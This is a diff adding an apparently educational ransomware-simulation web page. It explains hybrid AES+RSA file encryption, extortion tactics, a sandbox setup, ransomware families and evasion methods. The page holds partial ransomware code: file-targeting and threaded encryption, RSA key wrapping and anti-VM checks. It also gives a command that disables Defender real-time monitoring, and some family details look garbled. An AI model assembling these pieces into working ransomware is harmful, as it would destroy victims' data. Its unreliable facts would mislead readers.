+          <div style="color:var(--tx3)">    Holds: RSA Private Key (never leaves C2)</div>
+          <div style="color:var(--tx3)">    Sends: RSA Public Key → victim machine</div>
+          <div style="margin:6px 0;color:var(--tx3)">────────────────────────────────</div>
+          <div><span class="ti">[Victim Machine — Encryption Process]</span></div>
+          <div style="color:var(--tx3)">1. Generate random AES-256 key per file</div>
+          <div style="color:var(--tx3)">2. Encrypt FILE with AES-256 key</div>
+          <div style="color:var(--tx3)">3. Encrypt AES key with RSA Public Key</div>
+          <div style="color:var(--tx3)">4. Append encrypted AES key to file</div>
+          <div style="color:var(--tx3)">5. Delete original file securely</div>
+          <div style="margin:6px 0;color:var(--tx3)">────────────────────────────────</div>
+          <div><span class="te">[Result]</span></div>
+          <div style="color:var(--tx3)">Without RSA private key (held by attacker)</div>
+          <div style="color:var(--tx3)">→ AES key cannot be decrypted</div>
+          <div style="color:var(--tx3)">→ Files cannot be recovered</div>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-code" style="color:var(--blu)"></i> Key Generation Concept</div>
+        <div class="code">
+<span class="cm"># EDUCATIONAL — CONCEPT ONLY</span>
+<span class="kw">from</span> cryptography.hazmat.primitives.asymmetric <span class="kw">import</span> rsa, padding
+<span class="kw">from</span> cryptography.hazmat.primitives.ciphers <span class="kw">import</span> Cipher, algorithms, modes
+<span class="kw">from</span> cryptography.hazmat.primitives <span class="kw">import</span> hashes, serialization
+<span class="kw">import</span> os
+
+<span class="kw">class</span> <span class="fn">HybridEncryptionConcept</span>:
+    <span class="cm">"""Demonstrates hybrid AES+RSA encryption used by ransomware"""</span>
+
+    <span class="kw">def</span> <span class="fn">generate_victim_aes_key</span>(self):
+        <span class="cm">"""New random 256-bit key per file"""</span>
+        <span class="kw">return</span> os.<span class="fn">urandom</span>(<span class="nm">32</span>)  <span class="cm"># 32 bytes = 256 bits</span>
+
+    <span class="kw">def</span> <span class="fn">encrypt_file_content</span>(self, plaintext: bytes, aes_key: bytes):
+        <span class="cm">"""AES-256-CBC encrypts the file"""</span>
+        iv = os.<span class="fn">urandom</span>(<span class="nm">16</span>)
+        cipher = <span class="fn">Cipher</span>(
+            algorithms.<span class="fn">AES</span>(aes_key),
+            modes.<span class="fn">CBC</span>(iv)
+        )
+        enc = cipher.<span class="fn">encryptor</span>()
+        <span class="kw">return</span> iv + enc.<span class="fn">update</span>(plaintext) + enc.<span class="fn">finalize</span>()
+
+    <span class="kw">def</span> <span class="fn">protect_aes_key_with_rsa</span>(self, aes_key: bytes, rsa_pub_key):
+        <span class="cm">"""RSA encrypts the AES key — requires attacker's private key to undo"""</span>
+        <span class="kw">return</span> rsa_pub_key.<span class="fn">encrypt</span>(
+            aes_key,
+            padding.<span class="fn">OAEP</span>(
+                mgf=padding.<span class="fn">MGF1</span>(algorithm=hashes.<span class="fn">SHA256</span>()),
+                algorithm=hashes.<span class="fn">SHA256</span>(),
+                label=<span class="kw">None</span>
+            )
+        )
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="lc4" class="lc-tab" style="display:none">
+    <div class="g2">
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-lock" style="color:var(--red)"></i> Stage 5 — File Encryption Process</div>
+        <div class="tl">
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">File Discovery</div><div class="tl-s">Recursively walks directories. Targets: .docx .xlsx .pdf .jpg .png .db .sql .pst .zip .rar</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Exclusion List</div><div class="tl-s">Skips: Windows system files, DLLs, EXEs (to keep system bootable). Skips CIS countries (some ransomware).</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Multi-threaded Encryption</div><div class="tl-s">Uses thread pools to encrypt many files simultaneously. WannaCry encrypted 10,000 files/minute.</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Extension Rename</div><div class="tl-s">Appends extension: .locked, .wncry, .ryuk, .conti to mark encrypted files</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Original File Deletion</div><div class="tl-s">Secure delete (overwrite) to prevent recovery via undelete tools</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Network Share Scanning</div><div class="tl-s">Scans and encrypts mapped drives, NAS devices, backup shares</div></div>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-code" style="color:var(--blu)"></i> File Traversal Concept</div>
+        <div class="code">
+<span class="cm"># EDUCATIONAL CONCEPT ONLY — NOT FUNCTIONAL</span>
+<span class="kw">import</span> os
+<span class="kw">from</span> pathlib <span class="kw">import</span> Path
+<span class="kw">from</span> concurrent.futures <span class="kw">import</span> ThreadPoolExecutor
+
+TARGET_EXTENSIONS = {
+    <span class="st">'.doc'</span>, <span class="st">'.docx'</span>, <span class="st">'.xls'</span>, <span class="st">'.xlsx'</span>,
+    <span class="st">'.pdf'</span>, <span class="st">'.jpg'</span>, <span class="st">'.png'</span>, <span class="st">'.mp4'</span>,
+    <span class="st">'.db'</span>, <span class="st">'.sql'</span>, <span class="st">'.zip'</span>, <span class="st">'.pst'</span>
+}
+EXCLUDE_DIRS = {<span class="st">'Windows'</span>, <span class="st">'Program Files'</span>, <span class="st">'$Recycle.Bin'</span>}
+
+<span class="kw">class</span> <span class="fn">FileEncryptorConcept</span>:
+
+    <span class="kw">def</span> <span class="fn">find_targets</span>(self, root: str):
+        <span class="cm">"""Walk filesystem finding encryptable files"""</span>
+        targets = []
+        <span class="kw">for</span> path <span class="kw">in</span> Path(root).<span class="fn">rglob</span>(<span class="st">'*'</span>):
+            <span class="kw">if</span> path.is_file():
+                <span class="kw">if</span> path.suffix.lower() <span class="kw">in</span> TARGET_EXTENSIONS:
+                    <span class="kw">if not</span> <span class="fn">any</span>(e <span class="kw">in</span> path.parts <span class="kw">for</span> e <span class="kw">in</span> EXCLUDE_DIRS):
+                        targets.<span class="fn">append</span>(path)
+        <span class="kw">return</span> targets
+
+    <span class="kw">def</span> <span class="fn">encrypt_all</span>(self, targets, encryptor):
+        <span class="cm">"""Multi-threaded encryption for speed"""</span>
+        <span class="kw">with</span> <span class="fn">ThreadPoolExecutor</span>(max_workers=<span class="nm">8</span>) <span class="kw">as</span> pool:
+            pool.<span class="fn">map</span>(encryptor.<span class="fn">encrypt_file</span>, targets)
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div id="lc5" class="lc-tab" style="display:none">
+    <div class="g2">
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-cash" style="color:var(--yel)"></i> Stage 6 — Extortion Mechanics</div>
+        <table class="tbl">
+          <thead><tr><th>Tactic</th><th>Description</th></tr></thead>
+          <tbody>
+            <tr><td><span class="badge b-r">Double Extortion</span></td><td style="font-size:11.5px">Encrypt AND exfiltrate data — pay or data gets published</td></tr>
+            <tr><td><span class="badge b-r">Triple Extortion</span></td><td style="font-size:11.5px">+ DDoS attack on victim while negotiating</td></tr>
+            <tr><td><span class="badge b-o">Countdown Timer</span></td><td style="font-size:11.5px">Demand increases every 24h to create urgency</td></tr>
+            <tr><td><span class="badge b-o">Leak Site</span></td><td style="font-size:11.5px">Dark web site listing victim names & stolen data</td></tr>
+            <tr><td><span class="badge b-y">Tor Payment</span></td><td style="font-size:11.5px">Bitcoin / Monero via .onion sites for anonymity</td></tr>
+            <tr><td><span class="badge b-y">Negotiation Chat</span></td><td style="font-size:11.5px">Live chat portal on dark web with "support"</td></tr>
+            <tr><td><span class="badge b-y">Free Decrypt Tease</span></td><td style="font-size:11.5px">Offer to decrypt 1 file free to prove key works</td></tr>
+          </tbody>
+        </table>
+      </div>
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-file-alert" style="color:var(--red)"></i> Why NOT Pay the Ransom</div>
+        <div class="tl">
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">No guarantee of recovery</div><div class="tl-s">35% of paying victims never receive a working decryption key</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Funds further attacks</div><div class="tl-s">Payment directly finances the criminal ecosystem and next attacks</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Marks you as a payer</div><div class="tl-s">You become a known target — 80% of payers are attacked again within a year</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">May violate OFAC sanctions</div><div class="tl-s">Paying sanctioned ransomware groups (like Evil Corp) can result in legal penalties</div></div>
+          <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Data still published</div><div class="tl-s">Even after payment, stolen data may still appear on leak sites</div></div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ SANDBOX ════════════════════════ -->
+<div class="page" id="page-sandbox">
+  <div class="alert a-y"><strong>⚠ Critical:</strong> Never run ransomware simulations on a host machine or shared network. This guide sets up a completely isolated VirtualBox environment.</div>
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-settings" style="color:var(--grn)"></i> VirtualBox Sandbox Setup Guide</div>
+      <div class="tl">
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Install VirtualBox 7.x</div><div class="tl-s">Download from virtualbox.org. Install on an isolated test machine or workstation only used for security research.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Create Windows 10 VM</div><div class="tl-s">Allocate 4GB RAM, 60GB dynamic disk. Use a licensed evaluation copy from Microsoft (180-day trial).</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">DISABLE all network adapters</div><div class="tl-s">VM Settings → Network → Adapter 1 → <strong style="color:var(--red)">Uncheck "Enable Network Adapter"</strong>. Critical step.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">DISABLE shared folders</div><div class="tl-s">Never enable Shared Folders between host and VM. This can allow encryption of host files.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">DISABLE clipboard sharing</div><div class="tl-s">VM Settings → General → Advanced → Shared Clipboard: <strong style="color:var(--red)">Disabled</strong></div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Take a clean snapshot</div><div class="tl-s">Machine → Take Snapshot → "Clean State". Restore this snapshot after every experiment.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Create dummy test files</div><div class="tl-s">Generate 100+ dummy .txt, .docx, .jpg files in C:\TestFiles\ to observe encryption behaviour.</div></div>
+        <div class="tl-item"><div class="tl-dot pend"></div><div class="tl-t">Install Python 3.11 in VM</div><div class="tl-s">Install Python + cryptography, psutil, pywin32 libraries inside the VM only.</div></div>
+        <div class="tl-item"><div class="tl-dot pend"></div><div class="tl-t">Install monitoring tools</div><div class="tl-s">Process Monitor, Wireshark (offline), Autoruns, ProcDump inside the VM for observation.</div></div>
+      </div>
+    </div>
+    <div>
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-box" style="color:var(--blu)"></i> Sandbox Architecture</div>
+        <div class="sandbox-wrap">
+          <div class="sandbox-label">⚠ ISOLATED ENVIRONMENT</div>
+          <div class="vm-box">
+            <div class="vm-title"><i class="ti ti-device-desktop"></i> Host Machine (Your PC)</div>
+            <div style="font-size:11.5px;color:var(--tx2)">VirtualBox installed here. No samples, no execution here.</div>
+          </div>
+          <div style="text-align:center;font-size:18px;margin:4px 0;color:var(--bd3)">↕ Hypervisor Layer (VirtualBox)</div>
+          <div class="vm-box" style="border-color:var(--rb)">
+            <div class="vm-title" style="color:var(--red)"><i class="ti ti-virus"></i> Analysis VM — Windows 10 (No Network)</div>
+            <div style="font-size:11.5px;color:var(--tx2);margin-bottom:8px">All simulation runs here. Network: DISABLED. Clipboard: DISABLED. Shared Folders: DISABLED.</div>
+            <div style="display:flex;gap:6px;flex-wrap:wrap">
+              <span class="badge b-b">Python 3.11</span>
+              <span class="badge b-b">Process Monitor</span>
+              <span class="badge b-b">Autoruns</span>
+              <span class="badge b-b">Wireshark</span>
+              <span class="badge b-r">Test Files Only</span>
+              <span class="badge b-g">Snapshot Enabled</span>
+            </div>
+          </div>
+          <div class="vm-box" style="border-color:var(--gb);margin-top:8px">
+            <div class="vm-title" style="color:var(--grn)"><i class="ti ti-camera"></i> Clean Snapshot — Restore After Each Test</div>
+            <div style="font-size:11.5px;color:var(--tx2)">Restoring snapshot reverts all changes. Always restore before and after any experiment.</div>
+          </div>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-hd"><i class="ti ti-terminal" style="color:var(--grn)"></i> VM Setup Commands (Inside VM only)</div>
+        <div class="code">
+<span class="cm"># Run inside the VM PowerShell (NOT on host)</span>
+<span class="cm"># Step 1: Create test directory with dummy files</span>
+<span class="tp">New-Item</span> -Path <span class="st">"C:\TestFiles"</span> -ItemType Directory
+<span class="kw">1</span>..<span class="kw">50</span> | ForEach-Object {
+    <span class="st">"This is test document number $_"</span> | Out-File <span class="st">"C:\TestFiles\document$_.txt"</span>
+    <span class="st">"Spreadsheet data: row $_"</span> | Out-File <span class="st">"C:\TestFiles\data$_.csv"</span>
+}
+
+<span class="cm"># Step 2: Install Python dependencies</span>
+pip install cryptography psutil pywin32 watchdog
+
+<span class="cm"># Step 3: Disable Windows Defender (VM only, for testing)</span>
+Set-MpPreference -DisableRealtimeMonitoring $true
+
+<span class="cm"># Step 4: Start Process Monitor to observe all file/registry activity</span>
+<span class="cm"># Open Procmon.exe → Filter → Process Name → python.exe</span>
+
+<span class="cm"># Step 5: Take snapshot BEFORE running any simulation</span>
+<span class="cm"># In VirtualBox: Machine → Take Snapshot → "Pre-Test Clean State"</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ ENCRYPTION DEMO ═══════════════ -->
+<div class="page" id="page-encryption">
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-lock" style="color:var(--red)"></i> Live Encryption Demo (Browser-Safe)</div>
+      <div class="alert a-b" style="margin-bottom:12px">This demo runs <strong>entirely in the browser</strong> using JavaScript's SubtleCrypto API — the same AES-256 algorithm ransomware uses. No files are accessed.</div>
+      <div class="field"><label>Plaintext (simulated file content)</label><textarea class="inp" id="plaintext" style="min-height:80px">CONFIDENTIAL: Employee salary data for Q3 2024.
+John Smith: $95,000
+Jane Doe: $112,000
+Database password: Sup3rS3cure!</textarea></div>
+      <div class="field"><label>Encryption Key (AES-256 — 32 bytes hex)</label><input class="inp" id="encKey" placeholder="Auto-generated on encrypt…" readonly/></div>
+      <div class="brow">
+        <button class="btn btn-red" onclick="encryptDemo()"><i class="ti ti-lock"></i> Encrypt (AES-256)</button>
+        <button class="btn btn-grn" id="decBtn" onclick="decryptDemo()" disabled><i class="ti ti-lock-open"></i> Decrypt</button>
+        <button class="btn btn-ghost" onclick="resetEncDemo()"><i class="ti ti-refresh"></i> Reset</button>
+      </div>
+      <div class="pw" id="encProgWrap" style="display:none">
+        <div class="pl"><span id="encProgMsg">Encrypting…</span><span id="encProgPct">0%</span></div>
+        <div class="pt"><div class="pf" style="background:var(--red)" id="encProgFill"></div></div>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-file-text" style="color:var(--yel)"></i> Encryption State</div>
+      <div style="font-size:10px;color:var(--tx2);text-transform:uppercase;letter-spacing:.07em;margin-bottom:5px">Plaintext / Decrypted</div>
+      <div class="enc-box plain" id="plainBox">Plaintext will appear here…</div>
+      <div style="text-align:center;margin:8px 0;font-size:20px" id="encArrow">↓</div>
+      <div style="font-size:10px;color:var(--tx2);text-transform:uppercase;letter-spacing:.07em;margin-bottom:5px">Ciphertext (Encrypted)</div>
+      <div class="enc-box encrypted" id="cipherBox" style="min-height:60px;color:var(--tx3)">Ciphertext will appear here…</div>
+      <div id="encStatus" style="margin-top:10px;font-size:12.5px;color:var(--tx2)">Enter text and click Encrypt to begin.</div>
+    </div>
+  </div>
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-math" style="color:var(--pur)"></i> AES-256-CBC Explained</div>
+      <table class="tbl">
+        <thead><tr><th>Property</th><th>Value</th><th>Significance</th></tr></thead>
+        <tbody>
+          <tr><td>Algorithm</td><td class="mono">AES-256</td><td style="font-size:11px">Advanced Encryption Standard, 256-bit key</td></tr>
+          <tr><td>Mode</td><td class="mono">CBC</td><td style="font-size:11px">Cipher Block Chaining — each block depends on previous</td></tr>
+          <tr><td>Key Size</td><td class="mono">32 bytes</td><td style="font-size:11px">2²⁵⁶ possible keys — brute force impossible</td></tr>
+          <tr><td>Block Size</td><td class="mono">16 bytes</td><td style="font-size:11px">Input padded to multiples of 16 (PKCS#7)</td></tr>
+          <tr><td>IV (nonce)</td><td class="mono">16 bytes random</td><td style="font-size:11px">Different IV per file prevents pattern analysis</td></tr>
+          <tr><td>Speed</td><td class="mono">~1 GB/sec</td><td style="font-size:11px">Hardware-accelerated (AES-NI) on modern CPUs</td></tr>
+          <tr><td>Brute force time</td><td class="mono">~∞</td><td style="font-size:11px">Universe age × 10⁵⁰ at current computing power</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-key" style="color:var(--ora)"></i> RSA-2048 Key Protection</div>
+      <div style="font-size:13px;color:var(--tx2);line-height:1.8;margin-bottom:10px">RSA is used to protect the AES key. Without the attacker's RSA <strong style="color:var(--tx)">private key</strong>, the AES key cannot be recovered — making decryption mathematically impossible.</div>
+      <div class="code" style="font-size:11px">
+<span class="cm"># RSA Key Generation (Concept)</span>
+<span class="kw">from</span> cryptography.hazmat.primitives.asymmetric <span class="kw">import</span> rsa
+
+<span class="cm"># Attacker generates RSA keypair on their C2 server</span>
+private_key = rsa.<span class="fn">generate_private_key</span>(
+    public_exponent=<span class="nm">65537</span>,
+    key_size=<span class="nm">2048</span>   <span class="cm"># 2048-bit RSA</span>
+)
+public_key = private_key.<span class="fn">public_key</span>()
+
+<span class="cm"># Only public key is embedded in ransomware / sent to victim</span>
+<span class="cm"># Private key stays on C2 → ransom demand for it</span>
+
+<span class="cm"># Brute-forcing RSA-2048: ~10⁶¹⁷ operations</span>
+<span class="cm"># Not feasible with any current or near-future hardware</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ FILESYSTEM SIM ════════════════ -->
+<div class="page" id="page-filesystem">
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-folder" style="color:var(--blu)"></i> Simulated File System</div>
+      <div class="brow" style="margin-bottom:14px">
+        <button class="btn btn-red" onclick="runFSSim()"><i class="ti ti-lock"></i> Simulate Encryption</button>
+        <button class="btn btn-ghost" onclick="resetFS()"><i class="ti ti-refresh"></i> Reset Files</button>
+        <button class="btn btn-grn" id="decryptAllBtn" onclick="decryptAll()" disabled><i class="ti ti-lock-open"></i> Decrypt All (with key)</button>
+      </div>
+      <div class="pw" id="fsProg" style="display:none">
+        <div class="pl"><span id="fsProgMsg">Scanning…</span><span id="fsProgPct">0%</span></div>
+        <div class="pt"><div class="pf" style="background:var(--red)" id="fsProgFill"></div></div>
+      </div>
+      <div class="fs-tree" id="fsTree"></div>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-chart-bar" style="color:var(--ora)"></i> Encryption Statistics</div>
+      <div id="fsStats" style="font-size:13px;color:var(--tx2)">Run the simulation to see statistics.</div>
+      <div class="card-hd" style="margin-top:16px"><i class="ti ti-file-info" style="color:var(--yel)"></i> File Extension Targets</div>
+      <div style="display:flex;flex-wrap:wrap;gap:5px" id="extBadges"></div>
+      <div class="card-hd" style="margin-top:16px"><i class="ti ti-file-x" style="color:var(--red)"></i> Activity Log</div>
+      <div id="fsLog" style="font-family:'JetBrains Mono',monospace;font-size:11px;max-height:200px;overflow-y:auto;color:var(--tx3);line-height:1.9"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ RANSOM NOTE ═══════════════════ -->
+<div class="page" id="page-ransomnote">
+  <div class="alert a-r">All ransom notes shown are simulated examples for educational study only. Bitcoin addresses and Tor links are fictional.</div>
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-settings" style="color:var(--ora)"></i> Ransom Note Generator</div>
+      <div class="field"><label>Ransomware Family</label>
+        <select class="inp" id="rnFamily" onchange="updateRansomNote()">
+          <option value="wannacry">WannaCry (2017)</option>
+          <option value="ryuk">Ryuk (2018)</option>
+          <option value="revil">REvil / Sodinokibi (2019)</option>
+          <option value="conti">Conti (2020)</option>
+          <option value="lockbit">LockBit 3.0 (2022)</option>
+        </select>
+      </div>
+      <div class="field"><label>Victim Name / Company</label><input class="inp" id="rnVictim" value="ACME Corporation" oninput="updateRansomNote()"/></div>
+      <div class="field"><label>Ransom Amount (BTC)</label><input class="inp" id="rnAmount" value="3.5" oninput="updateRansomNote()"/></div>
+      <div class="card-hd" style="margin-top:14px"><i class="ti ti-analyze" style="color:var(--blu)"></i> Note Anatomy</div>
+      <table class="tbl">
+        <thead><tr><th>Element</th><th>Purpose</th></tr></thead>
+        <tbody>
+          <tr><td>Explanation</td><td style="font-size:11.5px">Tells victim what happened — builds psychological pressure</td></tr>
+          <tr><td>Proof of key</td><td style="font-size:11.5px">"We have your key" — establishes credibility</td></tr>
+          <tr><td>Countdown timer</td><td style="font-size:11.5px">Urgency — price doubles after deadline</td></tr>
+          <tr><td>Payment instructions</td><td style="font-size:11.5px">Bitcoin address + Tor contact link</td></tr>
+          <tr><td>Free decrypt offer</td><td style="font-size:11.5px">Decrypts 1 file to prove they hold the key</td></tr>
+          <tr><td>Data leak threat</td><td style="font-size:11.5px">Double extortion — pay or data is published</td></tr>
+          <tr><td>Support contact</td><td style="font-size:11.5px">Ironically professional customer service</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-file-alert" style="color:var(--red)"></i> Simulated Ransom Note Preview</div>
+      <div id="ransomNoteDisplay"></div>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ FAMILIES ══════════════════════ -->
+<div class="page" id="page-families">
+  <div class="card">
+    <div class="card-hd"><i class="ti ti-virus" style="color:var(--red)"></i> Major Ransomware Families — Analysis</div>
+    <table class="tbl">
+      <thead><tr><th>Family</th><th>Year</th><th>Encryption</th><th>Vector</th><th>Notable</th><th>Total Damage</th></tr></thead>
+      <tbody>
+        <tr><td><strong>WannaCry</strong></td><td class="mono">2017</td><td class="mono">AES-128+RSA</td><td><span class="badge b-r">EternalBlue</span></td><td style="font-size:11px">NHS, FedEx, Telefónica</td><td class="mono" style="color:var(--red)">$4B+</td></tr>
+        <tr><td><strong>NotPetya</strong></td><td class="mono">2017</td><td class="mono">AES-128</td><td><span class="badge b-r">Supply Chain</span></td><td style="font-size:11px">Maersk, Merck — wiperware</td><td class="mono" style="color:var(--red)">$10B+</td></tr>
+        <tr><td><strong>Ryuk</strong></td><td class="mono">2018</td><td class="mono">AES-256+RSA</td><td><span class="badge b-o">Trickbot/BazarLoader</span></td><td style="font-size:11px">Hospitals, municipalities</td><td class="mono" style="color:var(--ora)">$150M+</td></tr>
+        <tr><td><strong>Maze</strong></td><td class="mono">2019</td><td class="mono">ChaCha20+RSA</td><td><span class="badge b-o">RDP / Exploit</span></td><td style="font-size:11px">Invented double extortion</td><td class="mono" style="color:var(--ora)">$100M+</td></tr>
+        <tr><td><strong>REvil/Sodinokibi</strong></td><td class="mono">2019</td><td class="mono">AES-256+Elliptic Curve</td><td><span class="badge b-o">RaaS</span></td><td style="font-size:11px">Kaseya ($70M demand)</td><td class="mono" style="color:var(--ora)">$200M+</td></tr>
+        <tr><td><strong>Conti</strong></td><td class="mono">2020</td><td class="mono">AES-256+RSA</td><td><span class="badge b-o">Phishing/RDP</span></td><td style="font-size:11px">Costa Rica government</td><td class="mono" style="color:var(--ora)">$180M+</td></tr>
+        <tr><td><strong>BlackMatter</strong></td><td class="mono">2021</td><td class="mono">AES-128+RSA</td><td><span class="badge b-y">RaaS</span></td><td style="font-size:11px">Salami manufacturer NAKIVO</td><td class="mono" style="color:var(--yel)">$50M+</td></tr>
+        <tr><td><strong>LockBit 3.0</strong></td><td class="mono">2022</td><td class="mono">AES+ECC</td><td><span class="badge b-r">RaaS / Many</span></td><td style="font-size:11px">Boeing, Royal Mail</td><td class="mono" style="color:var(--red)">$91M (US alone)</td></tr>
+        <tr><td><strong>BlackCat/ALPHV</strong></td><td class="mono">2021</td><td class="mono">AES-256+ChaCha20</td><td><span class="badge b-r">RaaS</span></td><td style="font-size:11px">Written in Rust — fast</td><td class="mono" style="color:var(--red)">$300M+</td></tr>
+        <tr><td><strong>Clop</strong></td><td class="mono">2019</td><td class="mono">AES+RC4</td><td><span class="badge b-r">MOVEit CVE</span></td><td style="font-size:11px">2,600 orgs via MOVEit</td><td class="mono" style="color:var(--red)">$500M+</td></tr>
+      </tbody>
+    </table>
+  </div>
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-currency-bitcoin" style="color:var(--yel)"></i> Ransomware-as-a-Service (RaaS)</div>
+      <p style="font-size:13px;color:var(--tx2);line-height:1.8;margin-bottom:10px">Modern ransomware operates as a <strong style="color:var(--tx)">SaaS-like criminal business</strong>. Developers create and maintain the ransomware, then recruit "affiliates" who conduct attacks. Profits are split ~70/30 or 80/20.</p>
+      <div class="tl">
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Developer Group</div><div class="tl-s">Builds ransomware, manages C2, handles decryption keys, negotiates. Takes 20-30% cut.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Affiliates</div><div class="tl-s">Hackers who conduct the actual intrusions and deploy ransomware. Keep 70-80% of ransom.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Initial Access Brokers</div><div class="tl-s">Sell pre-compromised network access on dark web. Affiliates buy access instead of hacking in themselves.</div></div>
+        <div class="tl-item"><div class="tl-dot done"></div><div class="tl-t">Money Mules</div><div class="tl-s">Convert Bitcoin to fiat through layered transactions to launder proceeds.</div></div>
+      </div>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-trending-up" style="color:var(--pur)"></i> Encryption Algorithm Evolution</div>
+      <table class="tbl">
+        <thead><tr><th>Era</th><th>Algorithm</th><th>Weakness Found?</th></tr></thead>
+        <tbody>
+          <tr><td>2012 — Reveton</td><td class="mono">No encryption (fake)</td><td><span class="badge b-g">Bypassable</span></td></tr>
+          <tr><td>2013 — CryptoLocker</td><td class="mono">RSA-2048 + AES</td><td><span class="badge b-g">C2 seized (botnet)</span></td></tr>
+          <tr><td>2017 — WannaCry</td><td class="mono">AES-128 + RSA</td><td><span class="badge b-y">Kill switch found</span></td></tr>
+          <tr><td>2019 — REvil</td><td class="mono">AES-256 + ECC</td><td><span class="badge b-r">No weakness</span></td></tr>
+          <tr><td>2021 — BlackCat</td><td class="mono">AES-256 + ChaCha20</td><td><span class="badge b-r">No weakness</span></td></tr>
+          <tr><td>2023+ — Modern</td><td class="mono">Multi-alg hybrid</td><td><span class="badge b-r">Cryptographically solid</span></td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+</div>
+
+<!-- ══════════════════════ EVASION ════════════════════════ -->
+<div class="page" id="page-evasion">
+  <div class="g2">
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-eye-off" style="color:var(--pur)"></i> Anti-Detection Techniques</div>
+      <table class="tbl">
+        <thead><tr><th>Technique</th><th>How it works</th></tr></thead>
+        <tbody>
+          <tr><td><span class="badge b-r">Anti-VM</span></td><td style="font-size:11.5px">Checks for VirtualBox, VMware artifacts. Exits if detected (delays sandbox analysis)</td></tr>
+          <tr><td><span class="badge b-r">Anti-Sandbox</span></td><td style="font-size:11.5px">Checks for <3 files in Documents, uptime <10min, no mouse movement = sandbox</td></tr>
+          <tr><td><span class="badge b-o">Process Injection</span></td><td style="font-size:11.5px">Injects code into legitimate processes (explorer.exe, svchost.exe) to hide</td></tr>
+          <tr><td><span class="badge b-o">Obfuscation</span></td><td style="font-size:11.5px">Base64, XOR, string encryption of payload to bypass signature AV scanning</td></tr>
+          <tr><td><span class="badge b-o">Packer/Crypter</span></td><td style="font-size:11.5px">Compresses and encrypts the binary itself; decrypts only in memory at runtime</td></tr>
+          <tr><td><span class="badge b-y">LOLBins</span></td><td style="font-size:11.5px">Uses built-in Windows tools (PowerShell, certutil, mshta) to avoid AV detection</td></tr>
+          <tr><td><span class="badge b-y">Sleep / Delay</span></td><td style="font-size:11.5px">Sleeps 30-60 mins before activating. Sandbox timeout is usually 5 mins.</td></tr>
+          <tr><td><span class="badge b-y">AMSI Bypass</span></td><td style="font-size:11.5px">Patches Antimalware Scan Interface in memory so PowerShell scripts aren't scanned</td></tr>
+          <tr><td><span class="badge b-b">Fileless</span></td><td style="font-size:11.5px">Runs entirely in memory — never writes payload to disk, evades file-based AV</td></tr>
+          <tr><td><span class="badge b-b">Signed Binary</span></td><td style="font-size:11.5px">Uses stolen code-signing certificates to appear as legitimate software</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="card">
+      <div class="card-hd"><i class="ti ti-code" style="color:var(--blu)"></i> Anti-VM Detection Concept</div>
+      <div class="code">
+<span class="cm"># EDUCATIONAL CONCEPT ONLY — NOT FUNCTIONAL</span>
+<span class="cm"># Shows how ransomware detects analysis environments</span>
+
+<span class="kw">import</span> os, sys, time, subprocess
+<span class="kw">import</span> winreg
+
+<span class="kw">class</span> <span class="fn">AntiAnalysisConcept</span>:
+
+    <span class="kw">def</span> <span class="fn">detect_virtualbox</span>(self) -> bool:
+        <span class="cm"># Check VirtualBox registry keys</span>
+        vbox_keys = [
+            <span class="st">r"SOFTWARE\Oracle\VirtualBox Guest Additions"</span>,
